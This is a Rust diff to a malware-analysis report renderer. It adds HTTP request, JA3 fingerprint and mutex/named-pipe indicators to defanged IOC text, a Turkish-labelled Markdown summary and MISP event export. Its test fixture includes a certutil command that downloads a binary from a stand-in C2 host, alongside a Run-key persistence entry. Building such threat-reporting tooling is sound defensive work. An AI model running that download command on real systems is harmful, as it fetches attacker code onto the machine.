@@ -121,6 +121,14 @@ pub fn render_defanged_iocs(report: &AnalysisReport) -> String {
         &report.iocs.network_endpoints,
         true,
     );
+    push_section(&mut out, "HTTP Requests", &report.iocs.http_requests, false);
+    push_section(&mut out, "TLS JA3 Hashes", &report.iocs.ja3_hashes, false);
+    push_section(
+        &mut out,
+        "Mutexes & Named Pipes",
+        &report.iocs.mutexes_and_pipes,
+        false,
+    );
     push_section(&mut out, "Dropped Files", &report.iocs.dropped_files, false);
     push_section(&mut out, "Registry Keys", &report.iocs.registry_keys, false);
     push_section(&mut out, "Commands", &report.iocs.commands, false);
@@ -224,6 +232,9 @@ pub fn render_markdown_summary(report: &AnalysisReport) -> String {
     for (label, items, defang_all) in [
         ("Domainler", &report.iocs.domains, true),
         ("Ağ Bağlantıları", &report.iocs.network_endpoints, true),
+        ("HTTP İstekleri", &report.iocs.http_requests, false),
+        ("TLS JA3 Parmak İzleri", &report.iocs.ja3_hashes, false),
+        ("Mutex & Named Pipes", &report.iocs.mutexes_and_pipes, false),
         ("Bırakılan Dosyalar", &report.iocs.dropped_files, false),
         ("Registry Anahtarları", &report.iocs.registry_keys, false),
         ("Çalıştırılan Komutlar", &report.iocs.commands, false),
@@ -859,6 +870,33 @@ pub fn render_misp_event(report: &AnalysisReport) -> String {
             false,
         );
     }
+    for ja3 in &report.iocs.ja3_hashes {
+        push_attr(
+            "Network activity",
+            "ja3-fingerprint-md5",
+            ja3,
+            "Observed TLS ClientHello JA3 MD5",
+            true,
+        );
+    }
+    for req in &report.iocs.http_requests {
+        push_attr(
+            "Network activity",
+            "text",
+            req,
+            "Observed HTTP request metadata",
+            false,
+        );
+    }
+    for mutx in &report.iocs.mutexes_and_pipes {
+        push_attr(
+            "Artifacts dropped",
+            "mutex",
+            mutx,
+            "Mutex or named pipe indicator",
+            false,
+        );
+    }
     for dec in &report.decoded_commands {
         push_attr(
             "Artifacts dropped",
@@ -981,6 +1019,9 @@ mod tests {
                 dropped_files: vec![r"C:\Users\Public\drop.dll".to_string()],
                 registry_keys: vec![r"HKCU\...\Run\Updater = drop.exe".to_string()],
                 commands: vec!["certutil -urlcache -f http://c2.example.invalid/a.bin".to_string()],
+                http_requests: Vec::new(),
+                ja3_hashes: Vec::new(),
+                mutexes_and_pipes: Vec::new(),
             },
             total_events: 5,
             suite_correlation: None,
